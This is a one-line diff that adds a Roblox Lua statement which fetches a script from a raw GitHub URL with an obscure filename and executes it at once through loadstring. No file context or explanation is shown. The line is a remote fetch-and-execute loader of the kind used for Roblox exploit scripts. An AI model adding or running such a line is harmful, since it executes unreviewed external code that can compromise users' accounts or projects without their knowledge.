@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/rblx-api/loader/main/Jxjdjd.lua"))()
